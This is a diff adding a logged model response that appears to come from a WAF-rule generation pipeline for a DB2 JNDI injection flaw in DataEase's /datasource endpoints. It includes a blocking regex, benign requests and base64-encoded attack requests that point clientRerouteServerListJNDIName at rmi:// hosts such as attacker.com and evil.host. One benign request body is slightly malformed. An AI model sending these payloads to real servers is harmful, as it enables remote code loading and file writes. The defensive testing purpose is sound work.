@@ -1,0 +1,199 @@
+{
+ "request_sha256": "5101a503ad9611377f6755cea11bed8aca9edc08bed8ba2bad9d73d614bffe4f",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "other",
+          "capability": "An authenticated attacker can inject a JNDI reference (e.g., rmi://attacker-host/payload) into the DB2 datasource configuration's extraParams or jdbcUrl field. When the application later tests or uses the datasource connection, the DB2 JDBC driver processes the clientRerouteServerListJNDIName parameter, triggering a JNDI lookup that loads a malicious serialized object via AspectJWeaver, leading to arbitrary file write on the server.",
+          "invariant": "DB2 datasource connection strings must never contain JNDI-related parameters (specifically 'rmi' as a substring, case-insensitive) in either the jdbcUrl or extraParams fields, because the DB2 JDBC driver will interpret them as JNDI lookup directives.",
+          "attacker_inputs": "POST /datasource/save (and /datasource/update, /datasource/validate) with JSON body containing a datasource of type 'db2'. The attacker controls the configuration field (base64-encoded JSON) which decodes to a Db2 object with fields: jdbcUrl (string), extraParams (string), urlType (string), lHost, lPort, dataBase, schema. The fix in Db2.java:getJdbc() validates both jdbcUrl and the constructed URL (which includes extraParams) for the substring 'rmi' (case-insensitive) and throws an exception if found.",
+          "legitimate_traffic": "Authenticated DataEase users (analysts, admins) creating or updating DB2 datasources with normal connection parameters: hostname, port, database name, schema, and standard JDBC extra parameters like 'currentSchema=X;sslConnection=true;'. They do not use 'rmi' in any parameter.",
+          "surface_scope": "several_routes",
+          "methods": [
+           "POST",
+           "PUT",
+           "PATCH"
+          ],
+          "input_locations": [
+           "json_body"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "The fix in Db2.java adds a blocklist containing 'rmi' and checks both the raw jdbcUrl and the fully constructed JDBC URL (which incorporates extraParams) for this substring case-insensitively. The vulnerability is triggered when a DB2 datasource is saved/updated/validated and the configuration contains a JNDI parameter. The endpoint is /datasource/save (also update, validate) under the base path /datasource. The configuration is sent as a base64-encoded JSON in the 'configuration' field of the request body. We block any request to these endpoints where the decoded configuration (for type db2) contains 'rmi' in either jdbcUrl or extraParams. Since the WAF sees the raw request, we match the base64-encoded configuration field, first URL-decoding (in case it's form-encoded), then base64-decoding, then case-insensitive match for 'rmi'.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "route",
+           "path": "/datasource/save",
+           "more_paths": [
+            "/datasource/update",
+            "/datasource/validate"
+           ],
+           "conditions": [
+            {
+             "target": "ARGS:configuration",
+             "operator": "rx",
+             "value": "(?i)rmi",
+             "transforms": [
+              "urlDecodeUni",
+              "base64Decode",
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/datasource/save",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"id\":0,\"name\":\"test\",\"type\":\"db2\",\"configuration\":\"eyJqZGJjVXJsIjoiamRiYzpkYjI6Ly8xMjcuMC4wLjE6NTAwMS9CTFVEQjpjbGllbnRSZXJvdXRlU2VydmVyTGlzdEpORElOYW1lPXJtaTovLzEyNy4wLjAuMTo1MDM4OC9iNzNiMmQ7IiwiZXh0cmFQYXJhbXMiOiIiLCJ1cmxUeXBlIjoiaG9zdE5hbWUiLCJsaG9zdCI6IjEyNy4wLjAuMSIsInBvcnQiOjUwMDEsImRhdGFCYXNlIjoiQkxVREIiLCJzY2hlbWEiOiIifQ==\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/datasource/update",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"id\":1,\"name\":\"test\",\"type\":\"db2\",\"configuration\":\"eyJqZGJjVXJsIjoiIiwiZXh0cmFQYXJhbXMiOiJjbGllbnRSZXJvdXRlU2VydmVyTGlzdEpORElOYW1lPXJtaTovL2F0dGFja2VyLmNvbS9leHBsaW9pdCIsInVybFR5cGUiOiJob3N0TmFtZSIsImxIb3N0IjoiMTI3LjAuMC4xIiwicG9ydCI6NTAwMSwiZGF0YUJhc2UiOiJCTFVEQiIsInNjaGVtYSI6IiJ9\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/datasource/validate",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"id\":0,\"name\":\"test\",\"type\":\"db2\",\"configuration\":\"eyJqZGJjVXJsIjoiamRiYzpkYjI6Ly8xMjcuMC4wLjE6NTAwMS9CTFVEQjpjbGllbnRSZXJvdXRlU2VydmVyTGlzdEpORElOYW1lPXJtaTovL2V2aWwuaG9zdC9wYXlsb2FkIiwiZXh0cmFQYXJhbXMiOiIiLCJ1cmxUeXBlIjoiaG9zdE5hbWUiLCJsaG9zdCI6IjEyNy4wLjAuMSIsInBvcnQiOjUwMDEsImRhdGFCYXNlIjoiQkxVREIiLCJzY2hlbWEiOiIifQ==\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/datasource/save",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/x-www-form-urlencoded"
+            }
+           ],
+           "body": "configuration=eyJqZGJjVXJsIjoiamRiYzpkYjI6Ly8xMjcuMC4wLjE6NTAwMS9CTFVEQjpjbGllbnRSZXJvdXRlU2VydmVyTGlzdEpORElOYW1lPXJtaTovLzEyNy4wLjAuMTo1MDM4OC9iNzNiMmQ7IiwiZXh0cmFQYXJhbXMiOiIiLCJ1cmxUeXBlIjoiaG9zdE5hbWUiLCJsaG9zdCI6IjEyNy4wLjAuMSIsInBvcnQiOjUwMDEsImRhdGFCYXNlIjoiQkxVREIiLCJzY2hlbWEiOiIifQ%3D%3D"
+          },
+          {
+           "method": "POST",
+           "target": "/datasource/save",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"id\":0,\"name\":\"test\",\"type\":\"db2\",\"configuration\":\"eyJqZGJjVXJsIjoiamRiYzpkYjI6Ly8xMjcuMC4wLjE6NTAwMS9CTFVEQjpjbGllbnRSZXJvdXRlU2VydmVyTGlzdEpORElOYW1lPXJtaTovLzEyNy4wLjAuMTo1MDM4OC9iNzNiMmQ7IiwiZXh0cmFQYXJhbXMiOiIiLCJ1cmxUeXBlIjoiaG9zdE5hbWUiLCJsaG9zdCI6IjEyNy4wLjAuMSIsInBvcnQiOjUwMDEsImRhdGFCYXNlIjoiQkxVREIiLCJzY2hlbWEiOiIifQ==\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/datasource/save",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"id\":0,\"name\":\"test\",\"type\":\"db2\",\"configuration\":\"eyJqZGJjVXJsIjoiamRiYzpkYjI6Ly8xMjcuMC4wLjE6NTAwMS9CTFVEQjpjbGllbnRSZXJvdXRlU2VydmVyTGlzdEpORElOYW1lPXJtaTovLzEyNy4wLjAuMTo1MDM4OC9iNzNiMmQ7IiwiZXh0cmFQYXJhbXMiOiIiLCJ1cmxUeXBlIjoiaG9zdE5hbWUiLCJsaG9zdCI6IjEyNy4wLjAuMSIsInBvcnQiOjUwMDEsImRhdGFCYXNlIjoiQkxVREIiLCJzY2hlbWEiOiIifQ==\"}"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/datasource/save",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"id\":0,\"name\":\"prod-db2\",\"type\":\"db2\",\"configuration\":\"eyJqZGJjVXJsIjoiIiwiZXh0cmFQYXJhbXMiOiJjdXJyZW50U2NoZW1hPXB1YmxpYztzc2xDb25uZWN0aW9uPXRydWU7IiwidXJsVHlwZSI6Imhvc3ROYW1lIiwibEhvc3QiOiIxMC4wLjEuMTAiLCJwYXJ0Ijo1MDAwLCJkYXRhYmFzZSI6IlBST0RfREIiLCJzY2hlbWEiOiJQVUJMSUMifQ==\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/datasource/update",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"id\":1,\"name\":\"prod-db2\",\"type\":\"db2\",\"configuration\":\"eyJqZGJjVXJsIjoiamRiYzpkYjI6Ly8xMC4wLjEuMTA6NTAwMC9QUk9EX0RCIiwiZXh0cmFQYXJhbXMiOiIiLCJ1cmxUeXBlIjoiaG9zdE5hbWUiLCJsaG9zdCI6IjEwLjAuMS4xMCIsInBvcnQiOjUwMDAsImRhdGFCYXNlIjoiUFJPRF9EQiIsInNjaGVtYSI6IlBVQkxJQyJ9\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/datasource/validate",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"id\":2,\"name\":\"test-db2\",\"type\":\"db2\",\"configuration\":\"eyJqZGJjVXJsIjoiIiwiZXh0cmFQYXJhbXMiOiJzc2xDZXJ0aWZpY2F0ZT0vcGF0aC90by9jZXJ0LnBlbTtrZXlzdG9yZT0vcGF0aC90by9rZXkucGNrMTIiLCJ1cmxUeXBlIjoiaG9zdE5hbWUiLCJsaG9zdCI6IjE5Mi4xNjguMS41MCIsInBvcnQiOjUwMDAwLCJkYXRhYmFzZSI6IlRFU1RfREIiLCJzY2hlbWEiOiJURVNUIn0=\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/datasource/save",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"id\":0,\"name\":\"mysql-db\",\"type\":\"mysql\",\"configuration\":\"eyJob3N0IjoiMTI3LjAuMC4xIiwicG9ydCI6MzMwNiwiZGF0YWJhc2UiOiJ0ZXN0IiwidXNlcm5hbWUiOiJyb290IiwicGFzc3dvcmQiOiJwYXNzIn0=\"\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/datasource/save",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"id\":0,\"name\":\"pg-db\",\"type\":\"pg\",\"configuration\":\"eyJob3N0IjoiMTI3LjAuMC4xIiwicG9ydCI6NTQzMiwiZGF0YWJhc2UiOiJ0ZXN0IiwidXNlcm5hbWUiOiJwb3N0Z3JlcyIsInBhc3N3b3JkIjoicGFzcyJ9\"}"
+          }
+         ]
+        },
+        "id": "call-61b14968-d431-4e92-bd1f-a2b0cee3fa61"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 26252,
+   "candidatesTokenCount": 3437,
+   "thoughtsTokenCount": 100
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
